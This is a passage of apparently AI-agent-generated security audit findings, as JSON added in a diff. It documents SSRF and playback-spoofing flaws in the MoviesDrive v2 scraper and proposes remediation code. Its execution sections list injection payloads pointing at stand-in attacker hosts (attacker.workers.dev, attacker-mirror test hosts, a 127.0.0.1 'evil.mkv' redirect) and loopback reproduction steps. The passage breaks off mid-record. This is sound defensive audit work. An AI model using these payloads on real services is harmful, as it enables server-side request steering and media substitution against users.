+      "strategy": "Close the terminality and policy gaps on the fallback rung: (1) map EGRESS_PAYLOAD_TOO_LARGE terminal in fetchViaFetcher alongside EGRESS_PRIVATE so no policy refusal ever degrades to a fallback dial; (2) before the got-scraping dial in fetchText, run assertPublicProbeEntry + assertPublicProbeHop on the entry URL and fail closed (throw) on refusal; (3) set followRedirect:false and follow Locations manually with assertPublicProbeHop before every hop (the fetchRedirectChain cjs:226-235 shape), refusing private/non-public hops terminal; (4) keep assertPublicProbeUrl value checks on body-derived URLs before return.",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "// cjs:160 (fetchViaFetcher catch) — policy refusals are terminal, both codes:\nif (e && (e.code === 'EGRESS_PRIVATE' || e.code === 'EGRESS_PAYLOAD_TOO_LARGE')) {\n  return { kind: 'error', status: 403, code: e.code };\n}"
+        },
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "// cjs:190-198 (fetchText fallback rung) — guarded manual walk, fetchRedirectChain parity:\ntry { await assertPublicProbeHop(url); }\ncatch { throw new Error(`EGRESS_PRIVATE: refusing fallback dial ${url.slice(0, 80)}`); }\nconst res = await gotScraping(url, { headers, timeout: { request: timeout }, throwHttpErrors: false, followRedirect: false, http2: true });\nif (res.statusCode >= 300 && res.statusCode < 400 && res.headers.location) {\n  throw new Error(`EGRESS_PRIVATE: auto-follow disabled on fallback rung (Location ${String(res.headers.location).slice(0, 80)})`);\n}\nif (res.statusCode !== 200) throw new Error(`HTTP ${res.statusCode} for ${url.slice(0, 80)}`);\nreturn res.body;"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "medium",
+        "reason": "Requires the conjunction of an upstream-chosen URL targeting internal space and the guarded rung failing at network level or tripping the 12MB cap on that request; network-level failures against hostile/tarpitting upstreams are routine operationally (documented tarpit classes in the codebase), but the dual condition is not an every-request path and EGRESS_PRIVATE refusals stay terminal."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Unauthenticated internal-network dial with unchecked auto-follow and full body consumption from the addon process — internal service interaction/probing and a poisoned-content path into shipped stream links; no code execution, fixed non-secret headers (UA/Referer only), single shared process, and readback is limited to what link regexes can carry."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Complete path independently verified line-by-line in source (Fetcher.js guard/refusal shapes, fetchViaFetcher terminality mapping, unguarded fallback rung, production wiring, movieshunt_v2 parity contrast), and the loopback fixture was re-run independently: 8/8 checks, exit 0, observing the private-literal dial, the auto-followed 302 to a second private target, and full body consumption."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "moviesdrive_v2.gamer-page-mirror-urls-shipped-without-policy",
+    "title": "MoviesDrive v2 ships upstream-adopted URLs (wp-json permalink, gamer-page var-url, workers.dev/R2 mirrors) without the Task-338 adoption-time policy control — attacker-chosen PUBLIC hosts are dialed (DIAL) and unvalidated mirror URLs ship as primary play cards (SHIP)",
+    "description": "Three stacked adoption defects in src/nuvio/moviesdrive_v2.cjs share one missing control: the Task-338 adoption-time assertPublicProbeUrl/anchor step. (a) searchMoviesdrive adopts the wp-json h.url VERBATIM as permalink (cjs:405); pickBestPost selects purely on title score (threshold 0.6, cjs:474) with no URL policy; getDownloadLinks dials the permalink verbatim when startsWith('http') (cjs:571-572) — DIAL sink of an attacker-chosen PUBLIC host. (b) resolveFileUrl adopts gamerUrl via a fully unanchored capture /var\\s+url\\s*=\\s*'([^']+)'/ (cjs:976-977) and fetches it (cjs:995) — a second DIAL sink with no host anchor. (c) workerUrl (two arbitrary labels + attacker-registrable .workers.dev suffix, cjs:1005-1010) and r2Url (cjs:1029-1030) are adopted from that bridge HTML, gated ONLY by liveness probes (headOk cjs:1425, status-only code at cjs:821-834; rangeOk cjs:1442, status-only code at cjs:839-853 — availability, not policy), then selected as PRIMARY playUrl (cjs:1471-1476) and shipped via buildStream (cjs:1494) — SHIP sink; the wrapper passes the URL through verbatim (MoviesDriveV2.js:205) and nuvioHelpers.buildStreamResults only checks startsWith('http'). Parity contrast: the same file policy-checks its sibling adoptions (dl.php link param and googleusercontent/lh3 body matches) via assertPublicProbeUrl at cjs:319/325/327. Honest bound: with production wiring (MoviesDriveV2.js:117 injects the addon Fetcher) PRIVATE targets are refused at the Fetcher rung (EGRESS_PRIVATE terminal, cjs:160→188); the demonstrated results are the DIAL of attacker-chosen PUBLIC hosts (permalink/gamerUrl faces) and the SHIP of unvalidated attacker-hosted mirror URLs (workerUrl/r2Url faces — content/playback spoofing of the requested title).",
+    "root_cause": "Task 338 added adoption-time policy (assertPublicProbeUrl / anchored adoption) only to the fetchRedirectChain path (cjs:232/319/325/327). The wp-json permalink adoption (cjs:405), the unanchored var-url gamerUrl adoption (cjs:976-977), and the workerUrl/r2Url mirror adoptions (cjs:1005-1010/1029-1030) never received that control; their only gates (headOk/rangeOk) verify availability, and the only egress policy on the fetch rungs lives in the injected Fetcher transport (cjs:160→188).",
+    "intended_behavior": "Every URL adopted from upstream bodies is policy-checked before it is dialed or shipped: wp-json permalinks are assertPublicProbeUrl-checked and anchored to the adopted site family; the var-url gamerUrl capture is anchored to the gamerxyt/hubcloud family before the bridge dial; workerUrl/r2Url adoptions are name/anchor policy-checked (not merely liveness-probed) before entering the ship-candidate set; keeping headOk/rangeOk strictly as secondary liveness.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 394,
+        "scope": "searchMoviesdrive(query, perPage)",
+        "description": "Entry: wp-json search reply is upstream-controlled content; each hit's h.url is attacker-influenceable (site compromise/hijack/rotation)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 405,
+        "scope": "searchMoviesdrive → result.permalink",
+        "description": "permalink: h.url || '' — verbatim adoption of the upstream URL with no policy or family anchor."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 474,
+        "scope": "pickBestPost threshold",
+        "description": "Title-score-only selection (bestScore >= 0.6) passes the poisoned post; no URL check anywhere in selection."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 572,
+        "scope": "getDownloadLinks → fetchText(url)",
+        "description": "DIAL sink: url = permalink.startsWith('http') ? permalink : (MAIN_URL + permalink) then fetchText(url) — the adopted permalink is dialed verbatim. Only the injected Fetcher rung refuses private names (cjs:160→188)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 977,
+        "scope": "resolveFileUrl → gamerUrl",
+        "description": "gamerUrl = html.match(/var\\s+url\\s*=\\s*'([^']+)'/)[1] — fully unanchored capture adopts an arbitrary attacker-chosen URL (any host, any scheme-shape)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 995,
+        "scope": "resolveFileUrl → fetchText(gamerUrl)",
+        "description": "DIAL sink: the adopted var-url string is fetched verbatim — no policy, no family anchor (fixture-verified public-shaped attacker bridge host dialed)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1009,
+        "scope": "resolveFileUrl → result.workerUrl",
+        "description": "workerUrl adopted from bridge HTML: https://<label>.<label>.workers.dev/<path>/<digits>/<file> — two arbitrary labels + attacker-registrable suffix; no policy."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1030,
+        "scope": "resolveFileUrl → result.r2Url",
+        "description": "r2Url adopted from bridge HTML: https://<label>.r2.cloudflarestorage.com/<path> — attacker-chosen bucket label/path; no policy."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1442,
+        "scope": "resolveQualityLink → rangeOk gate",
+        "description": "Only gate on r2Url is rangeOk (cjs:839-853: status 206/200 liveness) — availability, not policy; headOk gate on workerUrl at cjs:1425 is likewise status-only (cjs:821-834)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1472,
+        "scope": "resolveQualityLink → playUrl ladder",
+        "description": "Liveness-verified mirror wins PRIMARY: playUrl = r2AliveUrl (cjs:1471-1473) / workerAliveUrl (cjs:1474-1476)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/source/MoviesDriveV2.js",
+        "line": 205,
+        "scope": "handleInternal → enrichedStreams → buildStreamResults",
+        "description": "Wrapper passes s.url through verbatim; buildStreamResults' only gate is startsWith('http') and the result carries meta.nuvioProvider=true — no URL policy downstream."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1494,
+        "scope": "resolveQualityLink → buildStream(playUrl, …)",
+        "description": "SHIP sink: the attacker URL becomes the primary stream card (url verbatim, labeled with the requested TMDB title/quality)."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1494,
+        "scope": "resolveQualityLink → buildStream(playUrl,…)",
+        "description": "SHIP sink: the attacker mirror URL becomes the primary stream card (url verbatim, cjs:1080), labeled with the requested TMDB title/quality; wrapper already passed it through verbatim."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 405,
+        "description": "permalink: h.url || '' — verbatim wp-json adoption, no policy."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 474,
+        "description": "pickBestPost returns best title-scored post (>=0.6); URL never inspected."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 571,
+        "description": "const url = permalink.startsWith('http') ? permalink : (MAIN_URL + permalink) — dial decision on the adopted permalink."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 572,
+        "description": "const html = await fetchText(url, …) — the DIAL."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 319,
+        "description": "Parity contrast: sibling adoption (dl.php link param) IS policy-checked via assertPublicProbeUrl (also cjs:325/327)."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 976,
+        "description": "Unanchored capture html.match(/var\\s+url\\s*=\\s*'([^']+)'/) — arbitrary-string adoption."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 995,
+        "description": "await fetchText(gamerUrl, …) — adopted bridge host dialed verbatim."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1005,
+        "description": "workerUrl adoption regex (two labels + .workers.dev) — no policy gate."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1029,
+        "description": "r2Url adoption regex — no policy gate."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1425,
+        "description": "workerUrl's only gate: if (await headOk(resolved.workerUrl)) — liveness, not policy."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1442,
+        "description": "r2Url's only gate: if (await rangeOk(resolved.r2Url)) — liveness, not policy."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1494,
+        "description": "const primary = buildStream(playUrl, …) — SHIP of the attacker URL."
+      },
+      {
+        "file": "src/source/MoviesDriveV2.js",
+        "line": 205,
+        "description": "url: s.url — wrapper passes the scraper URL verbatim; buildStreamResults only requires the http prefix; result carries meta.nuvioProvider=true."
+      },
+      {
+        "file": "security-audit-runs/phoenix-analysis/run-13/agents/verifier5/scratch/v5t_verifier_fixtures.mjs",
+        "line": 1,
+        "description": "Verifier-built loopback battery, 4/4 pass: permalink DIAL face end-to-end incl. real got-rung dial to a public-shaped loopback attacker host; SHIP face end-to-end through getStreams AND wrapper; headOk liveness-only demonstration; repo-control parity check. Hunter13b battery re-run independently: 7/8 (T3's failure = fixture port artifact, not a control)."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "Poisoning requires attacker influence over upstream scraped content: the wp-json search reply (h.url), the hubcloud drive page (var url), or the gamer bridge page HTML — including attacker-registrable *.workers.dev subdomains and attacker-chosen r2.cloudflarestorage.com bucket labels/paths. The repo's own Task-338 rationale treats these adoptions as UPSTREAM-CONTROLLED."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "Egress bound depends on wiring: with the addon Fetcher injected (production) private targets are terminal-refused at the Fetcher rung; the unguarded got-scraping rung dials any adopted URL when the module runs without setTransport (CLI/require path) or after a Fetcher network-level failure (fetchViaFetcher returns null on status<400 network errors)."
+      },
+      {
+        "kind": "user_interaction",
+        "description": "Impact materializes at playback: a shipped attacker mirror URL is auto-played/selected by the player as the primary card for the requested title."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An attacker who controls (or injects content into) any upstream page the scraper reads — the wp-json search reply, a hubcloud drive page, or the gamer bridge page — can (1) point the scraper's next hop at any PUBLIC host of their choosing, which the addon dials from the server (permalink and var-url faces; content fetched and parsed from the attacker host), and (2) place workers.dev / R2 mirror URLs in the bridge HTML that become the PRIMARY playable card served to the player for the requested title — full playback/content spoofing (the player fetches attacker bytes labeled 'MoviesDrive | 2160p | …' with the real TMDB title). In default production wiring the Fetcher rung still refuses PRIVATE targets; public attacker hosts pass the repo's own name policy (verified: isPublicHttpUrl true for all three poisoned shapes), so nothing on the path refuses them.",
+      "payloads": [
+        "wp-json search reply: [{\"id\":1,\"title\":\"Download Fixture Title (2024) 2160p WEB-DL\",\"url\":\"https://cdn.attacker-mirror.v5t.test:<loopback-port>/poisoned-post\"}] — h.url adopted verbatim as permalink (cjs:405)",
+        "hubcloud drive page body: <script>var url = 'https://cdn.attacker-mirror.v5t.test:<loopback-port>/hubcloud.php?id=v5t';</script> — unanchored var-url capture (cjs:976-977) dialed at cjs:995",
+        "gamer bridge page body: <a href=\"https://my-live-serve.attacker.workers.dev/v/123/Fixture.Title.2024.2160p.mkv\">DL</a> https://attacker-bucket.r2.cloudflarestorage.com/poison/Fixture.Title.2024.2160p.mkv — adopted into the ship-candidate set (cjs:1009/1030) and shipped as primary playUrl (cjs:1472→1494)",
+        "negative control (refused in production wiring): permalink 'http://127.0.0.1:9/private-bridge' — Fetcher rung EGRESS_PRIVATE terminal (cjs:160→188); the repo's assertPublicProbeUrl also refuses it"
+      ],
+      "instructions": [
+        "Reproduce offline (loopback-only; dns.lookup patched so ONLY the v5t fixture names resolve to 127.0.0.1, all other names ENOTFOUND; self-signed cert for the loopback https attacker server; NODE_TLS_REJECT_UNAUTHORIZED=0): node security-audit-runs/phoenix-analysis/run-13/agents/verifier5/scratch/v5t_verifier_fixtures.mjs",
+        "Test A (permalink DIAL): stub setTransport with a recording fetcher that serves the poisoned wp-json reply and throws a network-shaped error for the permalink; run mdv2.getStreams('999001','movie') with global fetch stubbed for TMDB only; the got-scraping rung then really dials the poisoned permalink, which lands on the loopback attacker-content server.",
+        "Test B (SHIP): recording fetcher serves the full chain (wp-json → poisoned post → hubcloud token/search → drive page with var-url attacker bridge → bridge HTML carrying the workers.dev and R2 mirror URLs); rangeOk liveness is modeled by a stub returning a fake 206 for the R2 URL (real rangeOk is status-only code — no policy faked); headOk is exercised for real. Assert getStreams and wrapper.handleInternal ship the attacker R2 URL as the primary card.",
+        "Test C/D: headOk verdict logic against the live attacker-content loopback host; repo-control parity (assertPublicProbeUrl refuses private shapes but passes all three poisoned public shapes).",
+        "Cross-check: re-run hunter13b battery — node security-audit-runs/phoenix-analysis/run-13/agents/hunter13b/artifacts/h13b_fixtures.mjs"
+      ],
+      "observed_result": "v5t verifier fixtures: 4 passed, 0 failed (offline policy refused 2 non-fixture names = getMainUrl's real-domain candidates, fast-failed). A: searchResults[0].permalink === poisoned permalink VERBATIM; the poisoned permalink was recorded at the transport entry VERBATIM (getDownloadLinks handoff, cjs:571-572); the loopback attacker server received 'GET /poisoned-post' — the dial COMPLETED through the unguarded got-scraping rung after the stubbed Fetcher's network-shaped failure; chain then returned honest zero (page had no links). B: resolveFileUrl dialed the attacker bridge host via the var-url capture; resolved.workerUrl === attacker workers.dev URL and resolved.r2Url === attacker R2 URL verbatim; getStreams shipped 1 card with url === attacker R2 URL (source label 'R2-Direct', title bearing the requested 'Fixture Title' — playback/content spoofing); MoviesDriveV2.handleInternal passed the same URL through verbatim into shippable results with meta.nuvioProvider === true. C: headOk verdict logic returned true for the live attacker-content loopback host (server logged 'HEAD /live.mkv') — availability, not policy. D: isPublicHttpUrl true and assertPublicProbeUrl non-throwing for all three poisoned public shapes; the same control throws EGRESS_PRIVATE for http://127.0.0.1:9/x. Hunter13b re-run (independent): 7 passed, 1 failed — T3's end-to-end leg fails only because its fixture gpdl URL embeds a port the gpdl adoption regex cannot match; the SHIP fact it targeted is independently proven by Test B."
+    },
+    "remediation": {
+      "strategy": "Extend the Task-338 adoption-time control to every claimed face so adoption-time policy — not transport wiring or liveness — is the gate: (1) policy-check and family-anchor the wp-json permalink at adoption in searchMoviesdrive; (2) anchor the var-url gamerUrl capture to the gamerxyt/hubcloud family before the bridge dial at cjs:995; (3) name/anchor-policy the workerUrl and r2Url adoptions before they enter the ship-candidate set, keeping headOk/rangeOk strictly as secondary liveness; (4) close the rung-parity gap on the got-scraping fallback rung (owned by the fetchText candidate's fix).",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "// searchMoviesdrive (after decodeWpEntities)\npermalink: (() => { try { return assertPublicProbeUrl(h.url || ''); } catch { return ''; } })(),\n// … and refuse candidates whose permalink is empty (filter already drops empty permalinks)\n\n// resolveFileUrl — anchor the var-url bridge before dialing\nconst varUrlMatch = html.match(/var\\s+url\\s*=\\s*'([^']+)'/);\nif (varUrlMatch) {\n  try {\n    const gu = new URL(assertPublicProbeUrl(varUrlMatch[1]));\n    if (/(^|\\.)gamerxyt\\.com$/.test(gu.hostname)) gamerUrl = gu.href; // family-anchored only\n  } catch { /* not public / not anchored — refuse, let aHrefMatch fallback run */ }\n}\n\n// resolveFileUrl — policy the mirror adoptions before they become ship candidates\nif (workerMatch) {\n  const wu = new URL(workerMatch[0].replace(/&amp;/g, '&'));\n  if (isKnownMirrorFamily(wu.hostname)) result.workerUrl = wu.href; // else refuse: attacker-registrable *.workers.dev\n}\nif (r2Match) {\n  const ru = new URL(r2Match[0].replace(/&amp;/g, '&'));\n  if (isKnownR2Bucket(ru.hostname)) result.r2Url = ru.href; // else refuse\n}"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Requires attacker influence over the upstream scraped content (wp-json reply, hubcloud drive page, or gamer bridge HTML). These third-party scraping targets are treated as attacker-controllable by the repo's own Task-338 rationale, but a live poison is still an upstream-compromise precondition, and private-target impact is bounded by the Fetcher rung in production wiring."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Server-side dials to attacker-chosen PUBLIC hosts (content parsed from attacker HTML feeds further adoption) and full playback/content spoofing: an attacker workers.dev/R2 URL ships as the PRIMARY card under the requested title's name/quality labels (fixture-shipped verbatim with nuvioProvider trust), so the player fetches attacker bytes. No private-network reach in default wiring; no RCE; availability/quality degradation and content-substitution of the requested media."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Every cited line was re-read and matches. Grep confirms assertPublicProbeUrl/assertPublicProbeHop exist ONLY on the fetchRedirectChain path in this file. Hunter13b's battery was re-run independently (7/8; the failing leg's cause was identified as a fixture regex/port artifact, not a control) and a verifier-built loopback battery (4/4) demonstrated both faces end-to-end, including a real dial through the unguarded got-scraping rung and a full ship through getStreams + wrapper."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "moviesdrive_v2.probeGpdl-redirect-final-url-adopted-and-shipped-unvalidated",
+    "title": "MoviesDrive probeGpdl adopts the upstream redirect-chain FINAL URL as the primary playable card without the repo's public-URL adoption policy (ship face)",
+    "description": "probeGpdl follows the gpdl.hubcloud.* redirect chain with got-scraping followRedirect:true and returns res.url (the chain's FINAL URL) whenever the final host merely fails the single negative regex /^(pixel|gpdl|gpdl2)\\.hubcloud\\./ — an exclusion that accepts every non-hubcloud host, including private/loopback/link-local literals and arbitrary attacker-chosen hosts. resolveGpdlTarget returns that URL unchecked as { url: finalUrl, source: 'HubCloud-10Gbps' }; the seekable-first ship ladder adopts it as playUrl; buildStream ships it verbatim as the primary card url to addon clients, and the client/player then fetches it in the user's own principal. The repo-parity value policy for upstream-adopted URLs (assertPublicProbeUrl, imported at cjs:52 and applied to sibling adoptions at cjs:319/325/327 per Task 338) is never applied at this adoption point. Scope note (honest boundary): this record covers the SHIP face only — poisoned/untrusted card URL + playback steering; the server-side auto-follow dial of the same 302 is the separate confirmed candidate.",
+    "root_cause": "probeGpdl's only final-host gate is the negative-only regex /^(pixel|gpdl|gpdl2)\\.hubcloud\\./ (src/nuvio/moviesdrive_v2.cjs:919), so any upstream-chosen final URL whose host is not a hubcloud front passes — including private/loopback/link-local names. resolveGpdlTarget then adopts it verbatim (cjs:963; only the gamerxyt dl.php shape is decoded, and that decode itself requires a googleusercontent.com link, cjs:935). resolveQualityLink's ladder takes gpdlTarget.url as playUrl with only a googleusercontent-substring preference check (cjs:1477-1479), buildStream ships playUrl verbatim (cjs:1494 → url field cjs:1080), and the quality chain returns the card unfiltered (cjs:1534/1535). The Task 338 adoption policy — assertPublicProbeUrl for URLs ADOPTED FROM UPSTREAM (src/utils/guardedProbe.cjs:68-71) — is imported (cjs:52) but never applied to this adoption.",
+    "intended_behavior": "Per the repo's own Task 338 doctrine (comment at cjs:313-315: 'the link param is UPSTREAM-CONTROLLED — a private target must not ship as the resolved URL'), every URL adopted from an upstream redirect chain or body must pass assertPublicProbeUrl before it is returned to callers or shipped. The gpdl redirect FINAL URL is the same adoption class and should be value-checked at the resolveGpdlTarget return, failing closed to null (so the liveness-verified PixelDrain fallback runs) when the final URL is not public http(s).",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 919,
+        "scope": "probeGpdl (cjs:896-926)",
+        "description": "probeGpdl returns res.url — the FINAL URL of the upstream-controlled redirect chain followed with followRedirect:true — whenever the final host fails the negative-only regex; no public-URL policy is consulted and private/loopback/link-local hosts pass."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 963,
+        "scope": "resolveGpdlTarget (cjs:951-968)",
+        "description": "The probe's final URL is adopted unchecked and returned to the caller as { url: finalUrl, source: 'HubCloud-10Gbps' }; assertPublicProbeUrl is never called."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1477,
+        "scope": "resolveQualityLink (cjs:1258) seekable-first ladder",
+        "description": "gpdlTarget.url is adopted as playUrl (source HubCloud-10Gbps) whenever no liveness-verified PixelDrain/R2/worker mirror won the ladder; the only condition is a googleusercontent.com substring check, not a public-URL policy."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1494,
+        "scope": "resolveQualityLink → buildStream (cjs:1057-1104) → getStreams card list (cjs:1534/1535)",
+        "description": "buildStream(playUrl, …) ships the adopted URL verbatim as the PRIMARY card; the returned stream object's url field (cjs:1080) reaches addon clients, which fetch it in the user's own principal (same-principal bar — poisoned/untrusted card URL + playback steering)."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 919,
+        "description": "Negative-only final-host exclusion — accepts any non-hubcloud host, including private/link-local literals."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 963,
+        "description": "Unchecked adoption: return { url: finalUrl, source: 'HubCloud-10Gbps' }; with no assertPublicProbeUrl."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1477,
+        "description": "Ship ladder branch (1477-1479): playUrl = gpdlTarget.url — substring preference, not a security check."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1494,
+        "description": "const primary = buildStream(playUrl, …) — adopted URL enters the shipped card; chain returns [primary, …] unfiltered at cjs:1534/1535."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1080,
+        "description": "buildStream return object ships url verbatim with proxyHeaders keyed off substrings of the same unvalidated URL."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 52,
+        "description": "assertPublicProbeUrl is imported here but grep shows its only uses at cjs:319/325/327 (fetchRedirectChain sibling adoptions) — never on the probeGpdl/resolveGpdlTarget adoption."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 319,
+        "description": "Parity contrast in-source: Task 338 wraps the sibling gamerxyt dl.php link= adoption in assertPublicProbeUrl ('a private target must not ship as the resolved URL', comment 313-315); body-adoptions at 325/327 get the identical guard."
+      },
+      {
+        "file": "src/utils/guardedProbe.cjs",
+        "line": 68,
+        "description": "assertPublicProbeUrl (65-71): value check for URLs ADOPTED FROM UPSTREAM BODIES / redirect Locations; non-public http(s) throws EGRESS_PRIVATE."
+      },
+      {
+        "file": "security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts/s3_gpdl_private_ship.mjs",
+        "line": 121,
+        "description": "Independently re-run offline drive (verifier4, timeout 90s): the private-literal FINAL URL adopted from res.url ships as the ONLY card through real mdv2.getStreams; parity check confirms assertPublicProbeUrl refuses the identical URL — 6/6 checks, exit 0."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "Exploitation requires an attacker-chosen Location on the gpdl.hubcloud.* redirect chain — a compromised or misbehaving upstream front (or an on-path actor at that hop). Every resolve of a gpdl-class link auto-follows it, but the client request alone cannot steer the upstream."
+      },
+      {
+        "kind": "data_state",
+        "description": "The vulnerable branch executes when a gpdl-class mirror resolves and no liveness-verified PixelDrain/R2/worker mirror wins the ladder first (gpdl branch is 4th in the seekable-first ladder, cjs:1468-1479)."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "A hostile or compromised gpdl.hubcloud.* front answers the addon's redirect-following probe with 302 → any URL it chooses, including a private/link-local literal. probeGpdl's only exclusion is the hubcloud-front regex, so the attacker-chosen FINAL URL comes back from res.url, resolveGpdlTarget adopts it unchecked, it wins the PRIMARY card slot whenever no live pd/r2/worker mirror exists, and it ships to every addon client as a playable 'MoviesDrive | … | HubCloud-10Gbps' card. The client player then fetches that URL in the user's own principal — poisoned/untrusted card URL + playback steering (the server-side auto-follow dial of the same hop is the separate confirmed candidate and is not re-claimed here).",
+      "payloads": [
+        "upstream 302 Location: http://127.0.0.1:<ephemeral-port>/evil.mkv (loopback fixture standing in for any attacker-chosen final URL, incl. private/link-local literals)",
+        "hostile gpdl-class front modeled as https://gpdl.hubcloud.ist/?id=GPDLID1 (DNS modeled by an ESM loader hook that rewrites the host to a loopback server owned by the fixture)"
+      ],
+      "instructions": [
+        "Start two loopback servers: a front that answers every request with 302 → http://127.0.0.1:<port2>/evil.mkv, and a target that serves 200 video/x-matroska.",
+        "Register the ESM loader hook (agents/hunter13a/artifacts/s3_loader_got_rewrite.mjs) BEFORE importing moviesdrive_v2.cjs: it wraps the REAL got-scraping instance, rewrites https://gpdl.hubcloud.ist → the loopback front and short-circuits every other public host so the run stays bounded/offline.",
+        "Stub TMDB on global fetch and the upstream family (wp-json search → post page → hubcloud drive → gamerxyt bridge page carrying the gpdl 10Gbps link) via mdv2.setTransport({ text }) route table.",
+        "Await mdv2.getStreams('27205','movie',null,null) — the real probe dials the front with a real got socket, auto-follows the hostile 302, adopts res.url, and resolves the chain.",
+        "Inspect the returned cards' url fields; for contrast, call assertPublicProbeUrl on the shipped URL from src/utils/guardedProbe.cjs.",
+        "Artifact: /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts/s3_gpdl_private_ship.mjs (re-run independently by verifier4 with timeout 90s)."
+      ],
+      "observed_result": "Independent re-run (verifier4): 6/6 checks passed, exit 0. getStreams returned exactly one card: name='MoviesDrive | 1080p | Multi-Audio | HubCloud-10Gbps', url='http://127.0.0.1:36687/evil.mkv' — the private-literal FINAL URL adopted from res.url and shipped as the primary playable card. Observed dials: hitsFront=['HEAD /?id=GPDLID1'], hitsFinal=['HEAD /evil.mkv'] (the probe auto-followed the hostile 302 — that dial face belongs to the other candidate's record). Parity contrast: assertPublicProbeUrl('http://127.0.0.1:36687/evil.mkv') throws EGRESS_PRIVATE — the repo's own adoption policy refuses the exact URL the ship path shipped. No crash, no filter dropped the card."
+    },
+    "remediation": {
+      "strategy": "Apply the Task 338 adoption policy to the gpdl redirect FINAL URL at the adoption point: value-check it with assertPublicProbeUrl in resolveGpdlTarget before returning it, failing closed to null so the liveness-verified PixelDrain fallback runs. Optionally narrow probeGpdl's final-host acceptance from the negative-only hubcloud exclusion to a positive allow-shape (the intended workers.dev backend family / decoded gamerxyt bridge).",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "        // Task 338 parity (run-13): the gpdl redirect FINAL URL is UPSTREAM-CONTROLLED —\n        // value-check it like the sibling dl.php/body adoptions (cjs:319/325/327)\n        // before it can ship; fail closed so the PixelDrain fallback runs.\n        try {\n          return { url: assertPublicProbeUrl(finalUrl), source: 'HubCloud-10Gbps' };\n        } catch { return null; }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
